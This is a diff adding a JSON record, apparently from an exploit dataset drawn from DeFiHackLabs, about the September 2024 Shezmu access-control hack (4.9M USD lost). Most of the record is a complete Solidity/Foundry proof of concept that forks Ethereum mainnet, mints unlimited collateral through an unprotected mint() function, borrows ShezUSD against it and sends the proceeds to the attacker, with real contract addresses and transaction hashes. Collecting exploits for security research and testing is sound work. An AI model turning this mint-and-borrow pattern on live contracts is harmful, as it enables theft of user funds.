@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240920_shezmu",
+  "slug": "shezmu_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "Shezmu",
+  "attack_date": "2024-09-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Shezmu - Access Control - Lost: 4.9M USD - Lost: 4.9M USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 4.9M USD\n// Attacker : https://etherscan.io/address/0xa3a64255484ad65158af0f9d96b5577f79901a1d\n// Attack Contract : https://etherscan.io/address/0xEd4B3d468DEd53a322A8B8280B6f35aAE8bC499C\n// Vulnerable Contract : https://etherscan.io/address/0x641249dB01d5C9a04d1A223765fFd15f95167924\n// Attack Tx : https://etherscan.io/tx/0x39328ea4377a8887d3f6ce91b2f4c6b19a851e2fc5163e2f83bbc2fc136d0c71\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x641249dB01d5C9a04d1A223765fFd15f95167924#code\n\n// @Analysis\n// Post-mortem : https://medium.com/coinmonks/decoding-shezmus-4-9-million-exploit-10dc0266b25b\n// Twitter Guy : https://x.com/shoucccc/status/1837228053862437244\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant SHEZMU_VAULT_PROXY = 0x75a04A1FeE9e6f26385ab1287B20ebdCbdabe478;\naddress constant COLLATERAL_TOKEN = 0x641249dB01d5C9a04d1A223765fFd15f95167924;\naddress constant SHEZ_USD = 0xD60EeA80C83779a8A5BFCDAc1F3323548e6BB62d;\n\ncontract Shezmu is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 20794865 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = SHEZ_USD;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        AttackContract attackContract = new AttackContract();\n        attackContract.attack();\n    }\n}\n\ncontract AttackContract {\n    address attacker;\n    constructor() {\n        attacker = msg.sender;\n    }\n    function attack() public {\n        IShezmuCollateralToken(COLLATERAL_TOKEN).approve(SHEZMU_VAULT_PROXY, type(uint256).max);\n        uint256 amount = type(uint128).max - 1;\n        // Root cause: The Shezmu Vault collateral token contract mint() function \n        // lacks access control\n        // anyone can mint any amount of collateral token\n        IShezmuCollateralToken(COLLATERAL_TOKEN).mint(address(this), amount);\n\n        IShezmuVault vault = IShezmuVault(SHEZMU_VAULT_PROXY);\n        vault.addCollateral(amount);\n\n        // This step will mint new ShezUSD to the borrower\n        uint256 borrowAmount = 99999159998000000000000000000;\n        vault.borrow(borrowAmount);\n\n        IERC20 shezUSD = IERC20(SHEZ_USD);\n        shezUSD.transfer(attacker, shezUSD.balanceOf(address(this)));\n    }\n}\n\ninterface IShezmuCollateralToken {\n    function approve(address spender, uint256 amount) external returns (bool);\n    function mint(address to, uint256 amount) external;\n}\n\ninterface IShezmuVault {\n    function addCollateral(uint256 _colAmount) external;\n    function borrow(uint256 _amount) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-09/Shezmu_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "4.9M USD"
+  }
+}
